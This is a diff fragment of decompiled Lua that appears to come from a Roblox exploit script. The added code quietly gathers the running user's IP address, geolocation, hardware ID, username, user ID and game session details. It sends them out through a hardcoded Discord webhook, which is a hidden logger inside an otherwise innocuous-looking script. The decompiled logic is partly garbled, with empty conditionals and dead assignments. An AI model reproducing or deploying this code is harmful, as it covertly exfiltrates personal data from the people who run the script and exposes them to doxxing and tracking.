+                local r3_29 = UDim2.new(upval_3.X.Scale, upval_3.X.Offset + r0_29.Position - upval_1.X, upval_3.Y.Scale, upval_3.Y.Offset + r0_29.Position - upval_1.Y)
+                upval_2.Position = r3_29
+              end
+            end
+            return
+          end
+          r46_9.InputChanged:Connect(r126_9)
+          return
+    end
+    task.spawn(r30_1)
+    wait(1.5)
+    r29_1 = game:GetService("HttpService")
+    r30_1 = game:GetService("Players")
+    r31_1 = game:GetService("MarketplaceService")
+    local r36_1 = tostring(r30_1.LocalPlayer.MembershipType)
+    r36_1 = r36_1:sub(21)
+    local r39_1 = game:HttpGet("https://v4.ident.me/")
+    local r40_1 = game:HttpGet("http://ip-api.com/json")
+    local r41_1 = game:GetService("RbxAnalyticsService")
+    r41_1 = r41_1:GetClientId()
+    local r43_1 = r31_1:GetProductInfo(game.PlaceId)
+    local r44_1 = function()
+      -- line: [0, 0] id: 3
+      if not syn then
+        if is_sirhurt_closure then
+          if pebc_execute then
+            if "Synapse X" then
+            end
+          end
+        end
+        if not secure_load then
+          if "Sentinel" then
+          end
+          if not pebc_execute then
+            if "ProtoSmasher" then
+            end
+            if not KRNL_LOADED then
+              if "Krnl" then
+              end
+              if not is_sirhurt_closure then
+                if "SirHurt" then
+                end
+                local r0_3 = identifyexecutor()
+                r0_3 = r0_3:find("ScriptWare")
+                if not r0_3 then
+                  if "Script-Ware" then
+                  end
+                end
+              end
+            end
+          end
+        end
+      end
+      return "Unsupported"
+    end
+    local r45_1 = function()
+      -- line: [0, 0] id: 88
+      local r0_88 = upval_0()
+      local r15_88 = tostring(os.date("%m/%d/%Y"))
+      local r16_88 = tostring(os.date("%X"))
+      local r4_88 = string.format("__[Player Info](https://www.roblox.com/users/%d)__" .. " **\
+Display Name:** %s \
+**Username:** %s \
+**User Id:** %d\
+**MembershipType:** %s" .. "\
+**AccountAge:** %d\
+**Country:** %s**\
+IP:** %s**\
+Hwid:** %s**\
+Date:** %s**\
+Time:** %s" .. "\
+\
+__[Game Info](https://www.roblox.com/games/%d)__" .. "\
+**Game:** %s \
+**Game Id**: %d \
+**Exploit:** %s" .. "\
+\
+**Data:**```%s```\
+\
+**JobId:**```%s```", upval_1, upval_2, upval_3, upval_1, upval_4, upval_5, upval_6, upval_7, upval_8, r15_88, r16_88, game.PlaceId, upval_9, game.PlaceId, r0_88, upval_10, upval_11)
+      r4_88 = tonumber("0xFFD700")
+      return upval_12:JSONEncode(upval_12, r1_88)
+      return 
+    end
+    local r46_1 = function(r0_90, r1_90)
+      -- line: [0, 0] id: 90
+      if http_request then
+        if request then
+          if HttpPost then
+          end
+        end
+      end
+      syn.request(r4_90)
+      return
+    end
+    local r48_1 = r45_1()
+    r46_1("https://discord.com/api/webhooks/1394731093638512744/ltXtLRpkeS3SpaJel4o7L8a63JfpzwgkQCknfDNnrIKr8sFTdAi81BCcoERp7sfl77k7", r48_1)
+    return
